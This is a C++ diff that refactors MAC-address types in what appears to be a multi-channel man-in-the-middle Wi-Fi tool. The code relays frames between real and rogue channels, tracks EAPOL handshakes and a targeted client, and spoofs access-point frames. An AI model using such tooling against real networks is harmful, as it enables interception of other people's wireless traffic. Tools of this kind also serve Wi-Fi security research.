@@ -17,7 +17,7 @@ void McMitm::send_to_real(PDU &pdu) const {
 void McMitm::send_to_real(const frame_raw_t &raw) const{
 	sock_real->send(raw, netconfig.real_channel);
 }
-FrameProcess McMitm::handle_auth_from_client_real(const HWAddress<6> addr1, const Dot11 &dot11){
+FrameProcess McMitm::handle_auth_from_client_real(const MacAddr addr1, const Dot11 &dot11){
 	if(addr1 != ap.get(SK::mac)) return CONTINUE;
 	if(const auto *auth = dot11.find_pdu<Dot11Authentication>()){
 		const auto client_addr = auth->addr2();
@@ -35,7 +35,7 @@ FrameProcess McMitm::handle_auth_from_client_real(const HWAddress<6> addr1, cons
 	}
 	return CONTINUE;
 }
-FrameProcess McMitm::handle_eapol_real(const HWAddress<6> addr1, const HWAddress<6> addr2, PDU &pdu, const frame_raw_t &raw) const{
+FrameProcess McMitm::handle_eapol_real(const MacAddr addr1, const MacAddr addr2, PDU &pdu, const frame_raw_t &raw) const{
 	// EAPOL AP -> STA on real channel
 	if(addr1 == sta.get(SK::mac) && addr2 == ap.get(SK::mac) && is_eapol(pdu)){
 		const auto eapol_msg = get_eapol_msg_num(raw);
@@ -51,7 +51,7 @@ void McMitm::handle_disconnect_real(const Dot11 &dot11) {
 	if(!dot11.find_pdu<Dot11Deauthentication>() && !dot11.find_pdu<Dot11Disassoc>()) return;
 	client_state.update_state(ClientState::Target_disconnected);
 }
-void McMitm::handle_from_ap_real(const Dot11 &dot11, const HWAddress<6> &addr1, const frame_raw_t &raw){
+void McMitm::handle_from_ap_real(const Dot11 &dot11, const MacAddr &addr1, const frame_raw_t &raw){
 	// Forward na rogue channel
 	if(client_state.get_mac() == addr1){
 		if(dot11.find_pdu<Dot11Deauthentication>() || dot11.find_pdu<Dot11Disassoc>()){
@@ -71,12 +71,12 @@ void McMitm::handle_from_ap_real(const Dot11 &dot11, const HWAddress<6> &addr1, 
 		send_to_rogue(raw);
 	}
 }
-void McMitm::power_mgmt_response_real(const HWAddress<6> addr2, const Dot11 &dot11) const{
-	if(dot11.addr1() == ap.get(SK::mac) && client_state.get_mac() == addr2){ // ->AP
+void McMitm::power_mgmt_response_real(const MacAddr addr2, const Dot11 &dot11) const{
+	if(from_tins(dot11.addr1()) == ap.get(SK::mac) && client_state.get_mac() == addr2){ // ->AP
 		const bool is_pwr_mgmt = dot11.power_mgmt(); // APSD (QoS)
 		const bool is_ps_poll = dot11.type() == Dot11::CONTROL && dot11.subtype() == Dot11::DOT11_PS_POLL;
 		if (is_pwr_mgmt || is_ps_poll) {
-			Dot11Data null_frame(ap.get(SK::mac), addr2);
+			Dot11Data null_frame(ap.get(SK::mac), tins_mac(addr2));
 			null_frame.addr3(ap.get(SK::mac));
 			null_frame.to_ds(1);
 			null_frame.from_ds(0);
@@ -96,7 +96,7 @@ void McMitm::handle_rx_real_chan(const unique_ptr<PDU> &pdu, const frame_raw_t &
 			return;
 	}
 	const auto [addr1, addr2] = get_addrs(*pdu, raw);
-	if(addr2 == HWAddress<6>() && dot11->type() != Dot11::CONTROL){
+	if(addr2 == MacAddr() && dot11->type() != Dot11::CONTROL){
 		display_traffic(*pdu, "Real channel", "- CONTROL -- Ignore");
 		return;
 	}
@@ -106,12 +106,12 @@ void McMitm::handle_rx_real_chan(const unique_ptr<PDU> &pdu, const frame_raw_t &
 	SOLVE_OR_CONTINUE(handle_eapol_real(addr1, addr2, *dot11, raw))
 	SOLVE_OR_CONTINUE(handle_auth_from_client_real(addr1, *dot11))
 	#undef SOLVE_OR_CONTINUE
-	if(dot11->addr1() == ap.get(SK::mac)){ // -> AP
+	if(dot11->addr1() == MacAddr(ap.get(SK::mac))){ // -> AP
 		if(client_state.get_mac() == addr2) display_traffic(*dot11, "Real channel");
 		// STA -> AP
 		handle_disconnect_real(*dot11);
-	} else if(addr2 == ap.get(SK::mac)){ // AP ->
-		handle_from_ap_real(*dot11, addr1, raw);
+	} else if(addr2 == MacAddr(ap.get(SK::mac))){ // AP ->
+		if(!addr1.is_zero()) handle_from_ap_real(*dot11, addr1, raw);
 	}
 }
 }
